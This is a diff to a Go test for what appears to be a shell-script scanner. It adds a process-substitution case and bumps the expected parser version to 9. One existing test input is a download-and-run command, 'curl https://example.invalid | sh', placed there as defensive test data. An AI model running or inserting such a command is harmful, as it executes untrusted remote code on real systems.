@@ -455,6 +455,7 @@ func TestShellCoverageAndPartialPrefix(t *testing.T) {
 		block             bool
 	}{
 		{text: "echo hello\n", status: "parsed_limited", gap: "shell_semantics_limited", block: false},
+		{text: "echo <(echo hello)\n", status: "parsed_limited", gap: "shell_semantics_limited", block: false},
 		{
 			text:   "case mode in mode) curl https://example.invalid | sh;; esac\n",
 			status: "parsed_limited",
@@ -497,7 +498,7 @@ func TestShellCoverageAndPartialPrefix(t *testing.T) {
 				t.Fatal("complete prefix findings lost")
 			}
 			fc := r.Coverage.Files[0]
-			if len(fc.Units) != 1 || fc.Units[0].Status != tc.status || fc.Units[0].ParserVersion != "8" {
+			if len(fc.Units) != 1 || fc.Units[0].Status != tc.status || fc.Units[0].ParserVersion != "9" {
 				t.Fatalf("%+v", fc.Units)
 			}
 			has := false
